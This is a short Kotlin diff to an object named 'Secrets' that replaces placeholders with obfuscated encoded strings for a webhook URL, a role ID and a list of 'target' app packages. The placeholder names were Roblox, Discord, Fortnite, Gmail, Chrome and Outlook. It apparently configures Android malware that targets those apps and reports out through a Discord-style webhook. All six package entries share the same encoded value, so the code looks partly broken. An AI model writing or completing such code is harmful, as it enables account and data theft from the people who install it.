@@ -12,15 +12,15 @@ object Secrets {
         return String(out, Charsets.UTF_8)
     }
 
-    val WEBHOOK: String get() = dec("FILL_WEBHOOK")
-    val ROLE_ID: String get() = dec("FILL_ROLE")
+    val WEBHOOK: String get() = dec("FkxAUQgHUngEAwlaAAdDVx5XSwYWAQp/VkJbGwBDDA8XWARXXlJXHwdWXABeAgNfBAdTQw4YBhkVBkwNBENSSAAEAwQNBUAOUAdLQllaDwVe")
+    val ROLE_ID: String get() = dec("DBcXAw0UHwAWEw==")
 
     val TARGET_PACKAGES: Set<String> get() = setOf(
-        dec("FILL_ROBLOX"),
-        dec("FILL_DISCORD"),
-        dec("FILL_FORTNITE"),
-        dec("FILL_GMAIL"),
-        dec("FILL_CHROME"),
-        dec("FILL_OUTLOOK")
+        dec("GxQHA0xHABIXAQIGQAUTBw=="),
+        dec("GxQHA0xHABIXAQIGQAUTBw=="),
+        dec("GxQHA0xHABIXAQIGQAUTBw=="),
+        dec("GxQHA0xHABIXAQIGQAUTBw=="),
+        dec("GxQHA0xHABIXAQIGQAUTBw=="),
+        dec("GxQHA0xHABIXAQIGQAUTBw==")
     )
 }
